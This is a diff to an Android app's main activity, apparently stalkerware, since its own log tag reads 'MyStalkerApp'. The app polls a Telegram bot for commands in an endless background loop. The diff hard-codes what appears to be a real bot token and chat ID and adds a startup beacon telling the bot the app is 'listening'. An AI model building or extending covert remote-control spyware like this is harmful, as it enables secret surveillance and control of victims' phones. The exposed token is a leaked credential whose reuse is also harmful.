@@ -24,8 +24,7 @@ class MainActivity : AppCompatActivity() {
 
     companion object {
         private const val TAG = "MyStalkerApp"
-        // ضع هنا التوكن ومعرف الشات الخاص بك
-        private const val BOT_TOKEN = "YOUR_BOT_TOKEN_HERE"
+        private const val BOT_TOKEN = "8327643078:AAFrIcHq9YYYIWS2-u34_Dl5NaMd_-7hjNM"
         private const val CHAT_ID = "7600154306"
     }
 
@@ -66,6 +65,8 @@ class MainActivity : AppCompatActivity() {
         Log.d(TAG, "Started listening for commands...")
 
         Thread {
+            // إرسال رسالة تجريبية عند التشغيل للتأكد من عمل الاتصال
+            sendMessage("App started and listening...")
             while (true) {
                 try {
                     checkForCommands()
@@ -82,7 +83,9 @@ class MainActivity : AppCompatActivity() {
         val request = Request.Builder().url(url).build()
 
         httpClient.newCall(request).enqueue(object : Callback {
-            override fun onFailure(call: Call, e: IOException) {}
+            override fun onFailure(call: Call, e: IOException) {
+                Log.e(TAG, "Connection failed", e)
+            }
 
             override fun onResponse(call: Call, response: Response) {
                 if (response.isSuccessful) {
